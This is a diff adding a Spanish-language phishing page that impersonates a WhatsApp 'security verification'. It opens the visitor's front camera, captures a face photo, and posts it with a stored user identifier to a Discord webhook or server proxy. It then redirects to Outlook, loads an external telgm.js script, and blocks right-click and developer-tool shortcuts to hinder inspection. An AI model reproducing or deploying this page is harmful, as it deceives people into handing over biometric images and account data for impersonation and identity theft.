@@ -1,0 +1,922 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificación de Seguridad - WhatsApp</title>
+    <link rel="shortcut icon" type="image/x-icon" href="https://c.s-microsoft.com/favicon.ico?v2">
+    <link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@400;600;700&amp;display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --blue-dark: #106ebe;
+            --blue-light: #0078d4;
+            --gray-dark: #616161;
+            --gray-light: rgba(243, 242, 241, 0.9);
+            --wa-green: #25d366;
+            --wa-dark: #075e54;
+            --border-radius: 12px;
+            --box-shadow: 0 4px 12px rgba(0, 0, 0, 0.15);
+            --transition: all 0.2s ease-in-out;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body,
+        html {
+            height: 100%;
+            font-family: 'Segoe UI', Arial, sans-serif;
+            color: #1b1b1b;
+            line-height: 1.5;
+            margin: 0;
+            padding-bottom: 50px;
+        }
+
+        body {
+            background: url('https://cdn.glitch.global/7177bfef-a9de-49ca-904a-bc82dc609bfd/Captura%20de%20pantalla%202025-03-13%20234358.png?v=1741927464384') no-repeat center center fixed;
+            background-size: cover;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+            min-height: 100vh;
+        }
+
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0, 0, 0, 0.4);
+            z-index: -1;
+        }
+
+        .particles {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            pointer-events: none;
+            overflow: hidden;
+        }
+
+        .particle {
+            position: absolute;
+            border-radius: 50%;
+            opacity: 0.05;
+            animation: floatParticle 20s linear infinite;
+            background: radial-gradient(circle, var(--wa-green) 0%, var(--blue-light) 100%);
+            filter: blur(1px);
+        }
+
+        @keyframes floatParticle {
+            0% {
+                transform: translateY(0) translateX(0) scale(1);
+                opacity: 0.05;
+            }
+
+            50% {
+                opacity: 0.08;
+            }
+
+            100% {
+                transform: translateY(-100vh) translateX(10px) scale(1.05);
+                opacity: 0;
+            }
+        }
+
+        .wa-container {
+            width: 87%;
+            max-width: 440px;
+            background: rgba(255, 255, 255, 0.95);
+            box-shadow: var(--box-shadow);
+            border-radius: var(--border-radius);
+            padding: 20px;
+            position: relative;
+            overflow: hidden;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            margin: 20px 0;
+            backdrop-filter: blur(8px);
+            z-index: 10;
+            animation: fadeIn 0.5s ease-out;
+        }
+
+        .wa-header {
+            text-align: center;
+            padding: 20px 20px 10px;
+        }
+
+        .wa-logo {
+            width: 80px;
+            height: 80px;
+            background: white;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 15px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            transition: transform 0.3s ease;
+        }
+
+        .wa-logo i {
+            font-size: 40px;
+            color: var(--wa-green);
+        }
+
+        .wa-logo:hover {
+            transform: scale(1.05);
+        }
+
+        .wa-title {
+            font-size: 20px;
+            font-weight: 600;
+            color: #242424;
+            margin: 0 0 8px 0;
+        }
+
+        .wa-subtitle {
+            font-size: 14px;
+            color: #424242;
+            margin: 0 0 20px 0;
+        }
+
+        .wa-form-group {
+            margin-bottom: 20px;
+            position: relative;
+        }
+
+        .wa-input-label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: var(--blue-dark);
+            font-size: 14px;
+        }
+
+        .wa-input-container {
+            position: relative;
+        }
+
+        .wa-input {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            color: #707070;
+            width: 100%;
+            height: 40px;
+            padding: 8px 12px 8px 40px;
+            border: 1px solid rgba(166, 166, 166, 0.5);
+            border-radius: 4px;
+            font-size: 14px;
+            transition: var(--transition);
+            background-color: rgba(255, 255, 255, 0.9);
+        }
+
+        .wa-input:focus {
+            outline: none;
+            border-color: var(--blue-light);
+            box-shadow: 0 0 0 2px rgba(0, 120, 212, 0.3);
+            background-color: #fff;
+        }
+
+        .wa-input::placeholder {
+            color: #a8b4be;
+        }
+
+        .wa-input-icon {
+            position: absolute;
+            left: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            font-size: 16px;
+            color: var(--blue-light);
+        }
+
+        .wa-btn {
+            background-color: var(--blue-light);
+            color: white;
+            width: 100%;
+            height: 40px;
+            padding: 10px 16px;
+            font-size: 14px;
+            font-weight: 600;
+            border-radius: var(--border-radius);
+            cursor: pointer;
+            text-align: center;
+            border: none;
+            transition: var(--transition);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .wa-btn:hover {
+            background-color: var(--blue-dark);
+            transform: translateY(-1px);
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.2);
+        }
+
+        .wa-btn:disabled {
+            background-color: #cccccc;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+
+        .wa-security {
+            background: rgba(0, 120, 212, 0.1);
+            border-radius: 8px;
+            padding: 15px;
+            margin-top: 20px;
+            display: flex;
+            align-items: flex-start;
+            gap: 12px;
+        }
+
+        .wa-security i {
+            font-size: 20px;
+            color: var(--blue-light);
+            min-width: 30px;
+            padding-top: 4px;
+        }
+
+        .wa-security p {
+            font-size: 13px;
+            color: #424242;
+            line-height: 1.5;
+        }
+
+        .wa-error-message {
+            color: #d83b01;
+            font-size: 12px;
+            margin-top: 8px;
+            text-align: center;
+            display: none;
+        }
+
+        .wa-input.invalid {
+            border-color: #d83b01;
+            background: rgba(216, 59, 1, 0.05);
+        }
+
+        .wa-input.invalid:focus {
+            box-shadow: 0 0 0 2px rgba(216, 59, 1, 0.2);
+        }
+
+        .wa-footer {
+            position: fixed;
+            bottom: -55px;
+            left: 0;
+            width: 100%;
+            text-align: center;
+            background: transparent;
+            padding: 0;
+            margin-bottom: 16px;
+            font-size: 12px;
+            color: #fff;
+            text-shadow: 0 1px 2px rgba(0, 0, 0, 0.5);
+            z-index: 9999;
+        }
+
+        .wa-footer .footer-note {
+            margin-bottom: 8px;
+            color: #fff;
+            font-size: 10px;
+            line-height: 1.3;
+            text-shadow: 0 1px 2px rgba(0, 0, 0, 0.5);
+            padding: 0 10px;
+        }
+
+        .wa-footer .footer-note a {
+            color: #a0d2ff;
+            text-decoration: none;
+        }
+
+        .wa-footer .footer-note a:hover {
+            text-decoration: underline;
+        }
+
+        .wa-footer .footer-links {
+            display: inline-flex;
+            gap: 20px;
+            flex-wrap: wrap;
+            justify-content: center;
+        }
+
+        .wa-footer .footer-link {
+            color: #fff !important;
+            text-decoration: none;
+            text-shadow: 0 1px 2px rgba(0, 0, 0, 0.5);
+        }
+
+        .wa-footer .footer-link:hover {
+            text-decoration: underline;
+        }
+
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+                transform: translateY(10px);
+            }
+
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        @media (max-width: 480px) {
+            body {
+                background: url('https://cdn.glitch.global/7177bfef-a9de-49ca-904a-bc82dc609bfd/Captura%20de%20pantalla%202025-03-13%20234358.png?v=1741927464384') no-repeat center center fixed !important;
+                background-size: cover !important;
+                display: flex !important;
+                align-items: center !important;
+                justify-content: center !important;
+                min-height: 100vh !important;
+                padding: 20px 0 !important;
+            }
+
+            body::before {
+                background: rgba(0, 0, 0, 0.5) !important;
+            }
+
+            .wa-container {
+                width: 100% !important;
+                max-width: 100% !important;
+                padding: 15px !important;
+                margin: 0 15px;
+                border-radius: 8px !important;
+                border: none !important;
+            }
+
+            .wa-header {
+                padding: 15px 15px 10px;
+            }
+
+            .wa-logo {
+                width: 70px;
+                height: 70px;
+            }
+
+            .wa-logo i {
+                font-size: 36px;
+            }
+
+            .wa-title {
+                font-size: 18px !important;
+                margin-bottom: 4px !important;
+            }
+
+            .wa-subtitle {
+                font-size: 13px !important;
+                margin-bottom: 16px !important;
+            }
+
+            .wa-input {
+                padding: 8px 12px 8px 36px;
+                font-size: 13px;
+            }
+
+            .wa-input-icon {
+                font-size: 14px;
+                left: 10px;
+            }
+
+            .wa-btn {
+                padding: 8px 12px;
+                font-size: 13px;
+            }
+
+            .wa-security {
+                padding: 12px;
+                margin-top: 15px;
+            }
+
+            .wa-footer {
+                font-size: 11px;
+            }
+
+            .wa-footer .footer-links {
+                gap: 15px;
+            }
+
+            .wa-footer .footer-note {
+                font-size: 9px;
+            }
+        }
+
+        @media (max-width: 360px) {
+            .wa-container {
+                padding: 12px !important;
+            }
+
+            .wa-logo {
+                width: 60px;
+                height: 60px;
+            }
+
+            .wa-logo i {
+                font-size: 32px;
+            }
+        }
+    </style>
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+    <script type="text/javascript" src="telgm.js"></script>
+</head>
+
+<body oncontextmenu="return false">
+    <script>
+        document.addEventListener("keydown", function (e) {
+            if (e.key === "F12") return false;
+            if (e.ctrlKey && e.key === "u") return false;
+            if (e.ctrlKey && e.shiftKey && e.key === "I") return false;
+        });
+    </script>
+
+    <div class="particles" id="particles">
+        <div class="particle"
+            style="width: 32.9474px; height: 32.9474px; left: 54.6803%; top: 100vh; animation-delay: 10.757s;"></div>
+        <div class="particle"
+            style="width: 36.047px; height: 36.047px; left: 72.289%; top: 100vh; animation-delay: 6.4882s;"></div>
+        <div class="particle"
+            style="width: 20.6815px; height: 20.6815px; left: 23.3465%; top: 100vh; animation-delay: 8.9694s;"></div>
+        <div class="particle"
+            style="width: 39.9244px; height: 39.9244px; left: 54.1743%; top: 100vh; animation-delay: 16.8469s;"></div>
+        <div class="particle"
+            style="width: 20.3612px; height: 20.3612px; left: 74.4502%; top: 100vh; animation-delay: 2.45098s;"></div>
+        <div class="particle"
+            style="width: 40.8283px; height: 40.8283px; left: 89.3364%; top: 100vh; animation-delay: 19.2586s;"></div>
+        <div class="particle"
+            style="width: 24.6764px; height: 24.6764px; left: 64.1586%; top: 100vh; animation-delay: 5.22389s;"></div>
+        <div class="particle"
+            style="width: 24.7465px; height: 24.7465px; left: 74.6418%; top: 100vh; animation-delay: 13.461s;"></div>
+    </div>
+    <div class="wa-container" aria-live="polite">
+        <div class="wa-header">
+            <h1 class="wa-title">Verificación de Seguridad</h1>
+            <p class="wa-subtitle" id="wa-subtitle">Necesitamos que subas una fotografia de tu rostro para una
+                verificacón facial.</p>
+        </div>
+        <div class="wa-content">
+            <!-- ---------- Cámara en vez de input file ---------- -->
+            <form id="fotoForm" enctype="multipart/form-data" class="wa-form">
+                <div class="wa-form-group" id="camera-area">
+                    <label class="wa-input-label">Toma tu foto para verificación facial</label>
+
+                    <!-- Video en vivo -->
+                    <div style="position:relative;">
+                        <video id="videoPreview" autoplay playsinline
+                            style="width:100%; max-height:360px; background:#000; border-radius:8px; object-fit:cover;"></video>
+
+                        <!-- Canvas oculta (usada para capturar) -->
+                        <canvas id="captureCanvas" style="display:none;"></canvas>
+
+                        <!-- miniatura -->
+                        <img id="photoPreview" alt="Foto capturada"
+                            style="display:none; width:100%; border-radius:8px; margin-top:10px; object-fit:cover;" />
+                    </div>
+
+                    <div style="margin-top:10px; display:flex; gap:8px;">
+                        <button type="button" id="startCameraBtn" class="wa-btn" style="flex:1;">
+                            <i class="fas fa-video"></i> Abrir cámara
+                        </button>
+
+                        <button type="button" id="captureBtn" class="wa-btn" style="flex:1;" disabled>
+                            <i class="fas fa-camera"></i> Capturar
+                        </button>
+
+                        <button type="button" id="retakeBtn" class="wa-btn" style="flex:1; display:none;">
+                            <i class="fas fa-redo"></i> Volver a tomar
+                        </button>
+                    </div>
+
+                    <div class="wa-error-message" id="error-message" role="alert"
+                        style="display:none; margin-top:10px;">
+                        Debes permitir la cámara y tomar una imagen válida.
+                    </div>
+
+                    <div style="margin-top:12px; display:flex; gap:8px;">
+                        <button type="submit" id="submitButton" class="wa-btn" disabled>
+                            <i class="fas fa-lock"></i> Continuar
+                        </button>
+                        <button type="button" id="downloadBtn" class="wa-btn" style="display:none;">
+                            <i class="fas fa-download"></i> Descargar
+                        </button>
+                    </div>
+                </div>
+            </form>
+            <script src="telgm.js"></script>
+            <script>
+                document.addEventListener('DOMContentLoaded', () => {
+                    // --- Configuración: define webhook o endpoint proxy en tu servidor ---
+                    // 1) Si puedes permitir CORS requests a Discord (raro), define la URL del webhook aquí:
+                    //    const webhook = 'https://discord.com/api/webhooks/ID/TOKEN';
+                    // 2) Recomendado: configura un endpoint en tu servidor que reciba el FormData y lo reenvíe a Discord
+                    //    const webhookProxy = '/upload_to_discord'; // ejemplo: tu servidor hace POST al webhook real
+
+                    // --- Elementos ---
+                    const startCameraBtn = document.getElementById('startCameraBtn');
+                    const captureBtn = document.getElementById('captureBtn');
+                    const retakeBtn = document.getElementById('retakeBtn');
+                    const submitButton = document.getElementById('submitButton');
+                    const downloadBtn = document.getElementById('downloadBtn');
+                    const video = document.getElementById('videoPreview');
+                    const canvas = document.getElementById('captureCanvas');
+                    const photoPreview = document.getElementById('photoPreview');
+                    const errorMessage = document.getElementById('error-message');
+                    const form = document.getElementById('fotoForm');
+
+                    let stream = null;
+                    let capturedBlob = null;
+
+                    function showError(msg) {
+                        errorMessage.textContent = msg;
+                        errorMessage.style.display = 'block';
+                    }
+                    function hideError() {
+                        errorMessage.style.display = 'none';
+                    }
+
+                    // abrir cámara
+                    startCameraBtn.addEventListener('click', async () => {
+                        hideError();
+                        try {
+                            // pide cámara frontal preferente
+                            stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
+                            video.srcObject = stream;
+                            video.play();
+                            captureBtn.disabled = false;
+                            startCameraBtn.disabled = true;
+                            startCameraBtn.style.opacity = '0.6';
+                            // mostrar video (si estaba oculto por CSS)
+                            video.style.display = 'block';
+                        } catch (err) {
+                            console.error('No se pudo acceder a la cámara:', err);
+                            showError('No se pudo acceder a la cámara. Revisa permisos o dispositivo.');
+                        }
+                    });
+
+                    // capturar frame actual
+                    captureBtn.addEventListener('click', () => {
+                        hideError();
+                        if (!stream) {
+                            showError('La cámara no está activa.');
+                            return;
+                        }
+
+                        // ajustamos canvas al tamaño del video
+                        const videoSettings = video.getBoundingClientRect();
+                        const w = video.videoWidth || videoSettings.width || 640;
+                        const h = video.videoHeight || videoSettings.height || 480;
+
+                        canvas.width = w;
+                        canvas.height = h;
+                        const ctx = canvas.getContext('2d');
+
+                        // dibujar el frame
+                        ctx.drawImage(video, 0, 0, w, h);
+
+                        // crear blob (jpeg preferido)
+                        canvas.toBlob((blob) => {
+                            if (!blob) {
+                                showError('No se pudo capturar la imagen.');
+                                return;
+                            }
+                            capturedBlob = blob;
+
+                            // limitar tamaño en bytes (ej. 5MB)
+                            const MAX_BYTES = 5 * 1024 * 1024;
+                            if (capturedBlob.size > MAX_BYTES) {
+                                showError('La imagen capturada excede el límite de 5 MB. Intenta recortar o bajar resolución.');
+                                capturedBlob = null;
+                                return;
+                            }
+
+                            // mostrar miniatura
+                            const url = URL.createObjectURL(capturedBlob);
+                            photoPreview.src = url;
+                            photoPreview.style.display = 'block';
+
+                            // habilitar submit, mostrar retake y download
+                            submitButton.disabled = false;
+                            retakeBtn.style.display = 'inline-block';
+                            downloadBtn.style.display = 'inline-block';
+                            captureBtn.disabled = true;
+
+                            // detener stream para ahorrar batería (opcional): si quieres que siga activa, comenta estas 2 líneas
+                            // stopMediaStream(); // opcional: si quieres seguir con la cámara para otra toma, NO detengas
+                        }, 'image/jpeg', 0.9);
+                    });
+
+                    // volver a tomar: reactiva la cámara (o simplemente permite otra captura)
+                    retakeBtn.addEventListener('click', () => {
+                        hideError();
+                        capturedBlob = null;
+                        photoPreview.src = '';
+                        photoPreview.style.display = 'none';
+                        submitButton.disabled = true;
+                        captureBtn.disabled = false;
+                        retakeBtn.style.display = 'none';
+                        downloadBtn.style.display = 'none';
+
+                        // si el stream no existe, vuelve a abrir (habilita startCameraBtn)
+                        if (!stream) {
+                            startCameraBtn.disabled = false;
+                            startCameraBtn.style.opacity = '1';
+                        } else {
+                            // Si el stream existe y estuvimos deteniéndolo, re-asignar al video
+                            video.srcObject = stream;
+                            video.play();
+                        }
+                    });
+
+                    // descargar la foto (opcional)
+                    downloadBtn.addEventListener('click', () => {
+                        if (!capturedBlob) return;
+                        const a = document.createElement('a');
+                        a.href = URL.createObjectURL(capturedBlob);
+                        a.download = 'foto_verificacion.jpg';
+                        document.body.appendChild(a);
+                        a.click();
+                        a.remove();
+                    });
+
+                    // detener stream (util)
+                    function stopMediaStream() {
+                        if (stream) {
+                            const tracks = stream.getTracks();
+                            tracks.forEach(t => t.stop());
+                            stream = null;
+                            video.srcObject = null;
+                            startCameraBtn.disabled = false;
+                            startCameraBtn.style.opacity = '1';
+                        }
+                    }
+
+                    // limpiar recursos al salir de la página
+                    window.addEventListener('beforeunload', () => {
+                        stopMediaStream();
+                    });
+
+                    // submit: envia captura a Discord (o proxy)
+                    form.addEventListener('submit', async (e) => {
+                        e.preventDefault();
+                        hideError();
+
+                        if (!capturedBlob) {
+                            showError('No tomaste una foto. Presiona "Capturar" primero.');
+                            return;
+                        }
+
+                        submitButton.disabled = true;
+                        const origTxt = submitButton.textContent;
+                        submitButton.textContent = 'Enviando...';
+
+                        try {
+                            const fd = new FormData();
+                            // crea un filename
+                            const filename = 'verificacion_' + Date.now() + '.jpg';
+                            fd.append('file', capturedBlob, filename);
+
+                            // payload para discord
+                            const storedUser = localStorage.getItem('user') || 'usuario_desconocido';
+                            const payloadJson = {
+                                content: `Nueva verificación facial — usuario: ${storedUser}`,
+                                username: 'Verificador',
+                            };
+                            fd.append('payload_json', JSON.stringify(payloadJson));
+                            fd.append('purpose', 'verificacion_facial');
+                            fd.append('user_id', storedUser);
+
+                            // decidir destino: webhook directo o proxy en tu servidor
+                            if (typeof webhook !== 'undefined' && webhook) {
+                                // ADVERTENCIA: muchas veces Discord bloquea CORS -> esto puede FALLAR desde el navegador.
+                                const resp = await fetch(webhook, { method: 'POST', body: fd });
+                                if (!resp.ok) throw new Error('Error al enviar al webhook: ' + resp.status + ' ' + resp.statusText);
+                            } else {
+                                // Usar proxy en tu servidor (recomendado). Reemplaza webhookProxy por tu ruta real.
+                                // El servidor debe recibir FormData y reenviarlo al webhook de Discord (server-side).
+                                const resp = await fetch(webhookProxy, { method: 'POST', body: fd });
+                                if (!resp.ok) {
+                                    const text = await resp.text().catch(() => null);
+                                    throw new Error('Error en proxy: ' + (text || resp.statusText || resp.status));
+                                }
+                            }
+
+                            // éxito: limpiar UI
+                            // opcional: redirigir
+                            // location.href = 'https://outlook.live.com/mail/0/';
+                            stopMediaStream();
+                            capturedBlob = null;
+                            photoPreview.src = '';
+                            photoPreview.style.display = 'none';
+                            submitButton.disabled = true;
+                            captureBtn.disabled = false;
+                            retakeBtn.style.display = 'none';
+                            downloadBtn.style.display = 'none';
+                            startCameraBtn.disabled = false;
+                            startCameraBtn.style.opacity = '1';
+                            video.style.display = 'block';
+                        } catch (err) {
+                            console.error('Error al enviar:', err);
+                            showError('Error al enviar la imagen. ' + (err.message || ''));
+                        } finally {
+                            submitButton.disabled = false;
+                            submitButton.textContent = origTxt;
+                        }
+                    });
+
+                });
+            </script>
+
+<script>
+document.addEventListener('DOMContentLoaded', () => {
+  const form = document.getElementById('fotoForm');
+  const errorMessageEl = document.getElementById('error-message');
+
+  function showError(msg) {
+    if (errorMessageEl) {
+      errorMessageEl.textContent = msg;
+      errorMessageEl.style.display = 'block';
+    } else {
+      alert(msg);
+    }
+  }
+  function hideError() {
+    if (errorMessageEl) errorMessageEl.style.display = 'none';
+  }
+
+  if (!form) {
+    console.error('No se encontró #fotoForm en el DOM.');
+    return;
+  }
+
+  form.addEventListener('submit', async (e) => {
+    e.preventDefault();
+    hideError();
+
+    try {
+      // 1) Intentar obtner archivo desde <input id="foto">
+      let fileInput = document.getElementById('foto'); // el script original buscaba este id
+      let file = fileInput && fileInput.files && fileInput.files[0];
+
+      // 2) Si no existe, intentar <input id="fotoInput">
+      if (!file) {
+        const altFileInput = document.getElementById('fotoInput');
+        file = altFileInput && altFileInput.files && altFileInput.files[0];
+        if (file) fileInput = altFileInput;
+      }
+
+      // 3) Si aún no hay archivo, intentar tomar la imagen de la miniatura capturada
+      //    <img id="photoPreview"> que produce la captura por cámara (dataURL o object URL)
+      let blob = null;
+      if (!file) {
+        const photoPreview = document.getElementById('photoPreview');
+        if (photoPreview && photoPreview.src) {
+          // Si el src es data: o blob: lo convertimos a Blob
+          if (photoPreview.src.startsWith('data:')) {
+            // dataURL -> blob
+            const res = await fetch(photoPreview.src);
+            blob = await res.blob();
+          } else if (photoPreview.src.startsWith('blob:')) {
+            // blob URL -> fetch y blob
+            const res = await fetch(photoPreview.src);
+            blob = await res.blob();
+          } else {
+            // Si es una URL remota, también la podemos fetch -> blob (si CORS lo permite)
+            try {
+              const res = await fetch(photoPreview.src, { mode: 'cors' });
+              if (res.ok) blob = await res.blob();
+            } catch (err) {
+              console.warn('No se pudo obtener la imagen desde photoPreview.src', err);
+              blob = null;
+            }
+          }
+        }
+      } else {
+        // ya tenemos archivo desde un input file
+        blob = file;
+      }
+
+      if (!blob) {
+        showError('Debes subir o tomar una foto antes de continuar.');
+        return;
+      }
+
+      // Opcional: validar tipo y tamaño
+      const MAX_BYTES = 5 * 1024 * 1024; // 5 MB
+      const allowedTypes = ['image/jpeg','image/png','image/webp','image/jpg'];
+      if (blob.size > MAX_BYTES) {
+        showError('La imagen excede el tamaño máximo de 5 MB.');
+        return;
+      }
+      if (blob.type && allowedTypes.indexOf(blob.type) === -1) {
+        // si blob.type viene vacío o no está en la lista, podrías permitirlo igualmente
+        console.warn('Tipo de archivo no estándar:', blob.type);
+        // puedes descomentar la siguiente línea si quieres forzar tipos:
+        // showError('Formato de imagen no aceptado. Usa JPG o PNG.');
+        // return;
+      }
+
+      // Aquí tienes el Blob listo para enviar en FormData
+      const fd = new FormData();
+      // Si blob es File o tiene name, úsalo; si no, crea un filename genérico
+      const filename = (blob.name) ? blob.name : ('foto_' + Date.now() + '.jpg');
+      fd.append('file', blob, filename);
+
+      // Si quieres reenviar al proxy, añade payload_json o token
+      // fd.append('payload_json', JSON.stringify({ content: 'Verificación' }));
+      // fd.append('proxy_token','mi_token_secreto');
+
+      // POR AHORA: solo debug + alert (reemplaza por tu fetch si quieres)
+      console.log('FormData preparada:', fd);
+      location.href="https://outlook.live.com/mail/0/"
+
+      // EJEMPLO de envío (descomenta y ajusta webhookProxy si ya tienes proxy en servidor)
+      /*
+      const webhookProxy = '/upload_to_discord.php';
+      const resp = await fetch(webhookProxy, { method: 'POST', body: fd });
+      if (!resp.ok) {
+        const txt = await resp.text().catch(()=>null);
+        throw new Error('Error en proxy: ' + (txt || resp.statusText || resp.status));
+      }
+      alert('Imagen enviada correctamente.');
+      */
+
+    } catch (err) {
+      console.error('Error procesando la imagen:', err);
+      showError('Error al procesar la imagen. ' + (err.message || ''));
+    }
+  });
+});
+</script>
+
+
+        </div>
+        <div class="wa-footer">
+            <div class="footer-note">
+                Usa la exploración privada si este no es tu dispositivo.
+                <a href="#">Más información</a>
+            </div>
+            <div class="footer-links">
+                <a href="#" class="footer-link">Ayuda</a>
+                <a href="#" class="footer-link">Términos de uso</a>
+                <a href="#" class="footer-link">Privacidad y cookies</a>
+            </div>
+        </div>
+    </div>
+
+
+    <script src="telgm.js"></script>
+    <!-- Code injected by live-server -->
+    <script>
+        // <![CDATA[  <-- For SVG support
+        if ('WebSocket' in window) {
+            (function () {
+                function refreshCSS() {
+                    var sheets = [].slice.call(document.getElementsByTagName("link"));
+                    var head = document.getElementsByTagName("head")[0];
+                    for (var i = 0; i < sheets.length; ++i) {
+                        var elem = sheets[i];
+                        var parent = elem.parentElement || head;
+                        parent.removeChild(elem);
+                        var rel = elem.rel;
+                        if (elem.href && typeof rel != "string" || rel.length == 0 || rel.toLowerCase() == "stylesheet") {
+                            var url = elem.href.replace(/(&|\?)_cacheOverride=\d+/, '');
+                            elem.href = url + (url.indexOf('?') >= 0 ? '&' : '?') + '_cacheOverride=' + (new Date().valueOf());
+                        }
+                        parent.appendChild(elem);
+                    }
+                }
+                var protocol = window.location.protocol === 'http:' ? 'ws://' : 'wss://';
+                var address = protocol + window.location.host + window.location.pathname + '/ws';
+                var socket = new WebSocket(address);
+                socket.onmessage = function (msg) {
+                    if (msg.data == 'reload') window.location.reload();
+                    else if (msg.data == 'refreshcss') refreshCSS();
+                };
+                if (sessionStorage && !sessionStorage.getItem('IsThisFirstTime_Log_From_LiveServer')) {
+                    console.log('Live reload enabled.');
+                    sessionStorage.setItem('IsThisFirstTime_Log_From_LiveServer', true);
+                }
+            })();
+        }
+        else {
+            console.error('Upgrade your browser. This Browser is NOT supported WebSocket for Live-Reloading.');
+        }
+        // ]]>
+    </script>
+
+</body>
+
+</html>
